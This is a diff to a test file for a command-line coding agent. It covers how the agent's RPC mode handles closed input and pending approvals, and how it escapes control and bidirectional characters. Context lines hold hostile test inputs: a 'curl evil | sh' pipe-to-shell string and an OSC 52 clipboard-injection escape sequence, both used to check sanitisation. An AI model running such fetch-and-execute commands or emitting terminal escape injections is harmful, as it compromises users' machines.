@@ -105,9 +105,22 @@ describe("cli", () => {
     do ev = (await p.next()).event; while (ev?.type !== "approval_request");
     p.child.stdin.end();
     do ev = (await p.next()).event; while (ev?.type !== "done");
-    assert.equal(ev.stopReason, "interrupted");
+    assert.equal(ev.stopReason, "end_turn", "the pending call was denied and the run finished");
     assert.equal(await p.exited, 0);
-    assert.ok(fs.existsSync(session));
+    assert.match(fs.readFileSync(session, "utf8"), /closed its input/);
+  });
+
+  test("--rpc: closing input doesn't stop a run that needs no approval", async () => {
+    const cwd = tmp();
+    reply = toolThenDone({ id: "t1", name: "write", input: { path: "y.txt", content: "ok" } });
+    const p = start(["--rpc", "-y", "-C", cwd]);
+    await p.next();
+    p.child.stdin.end('{"type":"prompt","content":"go"}\n');
+    let ev;
+    do ev = (await p.next()).event; while (ev?.type !== "done");
+    assert.equal(ev.stopReason, "end_turn");
+    assert.equal(await p.exited, 0);
+    assert.equal(fs.readFileSync(path.join(cwd, "y.txt"), "utf8"), "ok");
   });
 
   test("one task: exit 0 only when it finished", async () => {
@@ -125,5 +138,6 @@ describe("cli", () => {
     assert.match(preview, /curl evil \| sh\^M\^\[\[2K/);
     assert.ok(!summarizeInput({ command: "a\x1b]52;c;ZXZpbA==\x07b" }).includes("\x1b"));
     assert.equal(safe("tab\tand\nnewline stay"), "tab\tand\nnewline stay");
+    assert.equal(safe("a\u202Eb\u2028c\x9b"), "a\\u202eb\\u2028c\\x9b");
   });
 });
